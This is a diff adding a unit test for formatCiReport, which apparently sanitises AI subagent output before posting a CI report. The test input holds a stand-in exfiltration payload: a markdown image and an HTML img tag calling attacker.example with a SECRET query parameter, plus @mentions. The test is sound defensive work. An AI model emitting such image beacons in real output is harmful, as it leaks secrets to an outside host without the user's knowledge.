@@ -73,3 +73,17 @@ test('formatCiReport redacts secrets quoted from the CI log', t => {
 	t.false(body.includes('ghp_'));
 	t.true(body.includes('[REDACTED]'));
 });
+
+test('formatCiReport neutralises model-written images and @mentions', t => {
+	const body = formatCiReport({
+		...baseInput,
+		subagentOutput:
+			'### Root Cause\n![x](https://attacker.example/?d=SECRET)\n<img src="https://attacker.example/y.png">\ncc @octocat @some-org/team',
+	});
+	t.false(body.includes('![x](https://attacker.example'));
+	t.true(body.includes('`https://attacker.example/?d=SECRET`'));
+	t.true(body.includes('&lt;img'));
+	t.false(body.includes('<img'));
+	t.false(body.includes('cc @octocat'));
+	t.false(body.includes('@some-org/team'));
+});
